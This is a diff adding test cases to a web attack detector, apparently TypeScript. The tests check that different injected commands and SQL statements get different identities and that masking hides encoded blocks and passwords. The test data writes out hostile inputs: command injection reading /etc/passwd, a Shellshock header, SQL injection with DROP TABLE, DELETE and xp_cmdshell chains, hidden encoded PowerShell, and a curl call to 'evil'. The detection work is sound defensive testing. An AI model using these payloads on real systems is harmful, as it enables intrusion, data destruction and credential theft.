@@ -261,6 +261,136 @@ describe("webAttackSignal", () => {
     });
   });
 
+  describe("different commands and statements are different identities (#4232)", () => {
+    const digest = (target: string) =>
+      inspectRequestFields({ target, referer: "", ua: "" }).inspection?.digest;
+    const signal = (target: string) => webAttackSignal(target);
+    const shown = (target: string) => signal(target)?.matches[0].excerpt ?? "";
+    // The row as an importer writes it, masked the way it is for the AI.
+    const maskedRow = (target: string) =>
+      maskForCut(`[match: "${shown(target)}"] GET /page.aspx (host shop.example.test) (ua 'probe')`);
+    // Plainly synthetic base64: letters only, long enough to be read as an encoded block.
+    const block = (tail: string) => `${"QUJD".repeat(75)}${tail}`;
+
+    it.each([
+      ["cmd /c whoami", "cmd /c net user"],
+      ["bash -c 'id'", "bash -c 'cat /etc/passwd'"],
+      ["ls -la /var/www", "ls -la /home"],
+      ["whoami /priv", "whoami /groups"],
+      ["netstat -ano", "netstat -rn"],
+      ["cmd /c cd X & whoami", "cmd /c cd X & ipconfig"],
+      ["ls /home && id", "ls /root && id"],
+    ])("two commands in a cmd parameter: %s | %s", (one, two) => {
+      const first = digest(`/up.aspx?cmd=${one}`);
+      expect(first).toMatch(/^[0-9a-f]{16}$/);
+      expect(digest(`/up.aspx?cmd=${two}`)).not.toBe(first);
+      expect(shown(`/up.aspx?cmd=${one}`)).toBe(one);
+      expect(shown(`/up.aspx?cmd=${two}`)).toBe(two);
+    });
+
+    it.each([
+      [";net user", ";net localgroup administrators"],
+      [";cat /etc/passwd;id", ";cat /etc/passwd;uname -a"],
+    ])("two commands behind a separator: %s | %s", (one, two) => {
+      expect(digest(`/x?q=a${two}`)).not.toBe(digest(`/x?q=a${one}`));
+      expect(shown(`/x?q=a${one}`)).toBe(one);
+      expect(shown(`/x?q=a${two}`)).toBe(two);
+    });
+
+    it("two encoded PowerShell scripts that start the same", () => {
+      const target = (tail: string) => `/up.aspx?cmd=powershell -nop -w hidden -enc ${block(tail)}`;
+      expect(digest(target("Rlhb"))).not.toBe(digest(target("Rlhc")));
+      expect(digest(`${target("Rlhb")}&_=1`)).toBe(digest(target("Rlhb")));
+    });
+
+    it("two commands in a Shellshock User-Agent", () => {
+      const ua = (command: string) =>
+        inspectRequestFields({ target: "/", referer: "", ua: `() { :; }; /bin/bash -c '${command}'` })
+          .inspection?.digest;
+      expect(ua("id")).toMatch(/^[0-9a-f]{16}$/);
+      expect(ua("uname -a")).not.toBe(ua("id"));
+    });
+
+    it("padding around a command is no new identity", () => {
+      const first = digest("/up.aspx?cmd=cmd /c whoami");
+      expect(digest("/up.aspx?cmd=cmd /c whoami&_=1")).toBe(first);
+      expect(digest("/up.aspx?_=2&cmd=cmd /c whoami&rand=7")).toBe(first);
+      expect(digest("/x?q=aaaa;net user")).toBe(digest("/x?q=bbbbbb;net user"));
+    });
+
+    it.each([
+      ["1' OR 1=1;DROP TABLE users", "1' OR 1=1;DROP TABLE orders", "' OR 1=1;DROP TABLE users"],
+      [
+        "1' OR 1=1;EXEC xp_cmdshell 'whoami'",
+        "1' OR 1=1;EXEC xp_cmdshell 'net user'",
+        "' OR 1=1;EXEC xp_cmdshell 'whoami'",
+      ],
+      [
+        "1 UNION SELECT 1,2;DROP TABLE users",
+        "1 UNION SELECT 1,2;DROP TABLE orders",
+        "UNION SELECT 1,2;DROP TABLE users",
+      ],
+      [
+        "1;UPDATE users SET a=1 WHERE id=5 AND b=1",
+        "1;UPDATE accounts SET a=1 WHERE id=5 AND b=1",
+        ";UPDATE users SET a=1 WHERE id=5 AND b=1",
+      ],
+      [
+        "1;DELETE FROM users WHERE id=1 OR 1=1",
+        "1;DELETE FROM orders WHERE id=1 OR 1=1",
+        ";DELETE FROM users WHERE id=1 OR 1=1",
+      ],
+      ["1;DROP TABLE a;DROP TABLE b", "1;DROP TABLE a;DROP TABLE c", ";DROP TABLE a;DROP TABLE b"],
+    ])("a statement beside another SQL shape counts: %s | %s", (one, two, match) => {
+      const first = digest(`/x?id=${one}`);
+      expect(digest(`/x?id=${two}`)).not.toBe(first);
+      expect(signal(`/x?id=${one}`)?.families).toEqual(["sqli"]);
+      expect(shown(`/x?id=${one}`)).toBe(match);
+      for (const tail of ["&_=1", "&_=2", "-- aaaa", "-- bbbb"]) {
+        expect(digest(`/x?id=${one}${tail}`), tail).toBe(first);
+      }
+    });
+
+    it("two chains that turn on xp_cmdshell and run different commands", () => {
+      const chain = (command: string) =>
+        `/x?id=1;EXEC sp_configure 'xp_cmdshell',1;RECONFIGURE;EXEC xp_cmdshell '${command}'`;
+      expect(digest(chain("net user"))).not.toBe(digest(chain("whoami")));
+    });
+
+    it("an always-true condition alone is shown as before", () => {
+      expect(shown("/x?id=1' or 1=1")).toBe("' or 1=1");
+    });
+
+    it("masking hides an encoded block wherever the shown match is cut", () => {
+      for (let pad = 0; pad <= 45; pad++) {
+        for (const quote of ["", '"', "'"]) {
+          const command = `cmd /c ${"n".repeat(pad)} ${quote}powershell -ep bypass -enc ${block("Rlhb")}`;
+          const target = `/page.aspx?cmd=${command}`;
+          expect(shown(target).length, command).toBeLessThanOrEqual(60);
+          const row = maskedRow(target);
+          expect(row, command).not.toContain("QUJD");
+          expect(row, command).toContain("GET /page.aspx (host shop.example.test) (ua 'probe')");
+        }
+      }
+    });
+
+    it("an encoded block that ends where an open quote moves the cut stays hidden", () => {
+      for (let length = 16; length <= 24; length++) {
+        const command = `cmd /c "powershell -ep bypass -enc ${"QUJD".repeat(6).slice(0, length)}`;
+        expect(maskedRow(`/page.aspx?cmd=${command}`), command).not.toContain("QUJD");
+      }
+    });
+
+    it("a quoted password in a command hides itself and not the rest of the row", () => {
+      for (let pad = 0; pad <= 45; pad++) {
+        const command = `powershell -c "${"n".repeat(pad)};$password='${"Zq7".repeat(20)}'"`;
+        const row = maskedRow(`/page.aspx?cmd=${command}`);
+        expect(row, command).not.toContain("Zq7");
+        expect(row, command).toContain("GET /page.aspx (host shop.example.test) (ua 'probe')");
+      }
+    });
+  });
+
   it("returns the full match for identity and a bounded, escaped excerpt for display", () => {
     const long = `/x?q=;curl http://evil/${"a".repeat(200)}`;
     const r = webAttackSignal(long)!;
@@ -293,6 +423,11 @@ describe("webAttackSignal", () => {
       "1;drop a-".repeat(MAX_FIELD / 9),
       ";update a".repeat(MAX_FIELD / 9),
       "=".repeat(MAX_FIELD),
+      "&cmd=ls".repeat(MAX_FIELD / 7),
+      `/x?${"&cmd=ls".repeat(MAX_FIELD / 7 - 1)}`,
+      `/x?${"&cmd=cmd ".repeat(MAX_FIELD / 9 - 1)}`,
+      `/x?q=a${";id ".repeat(MAX_FIELD / 4 - 2)}`,
+      "1 or 1=1;drop a".repeat(MAX_FIELD / 15),
     ];
     for (const shape of shapes) {
       const t0 = performance.now();
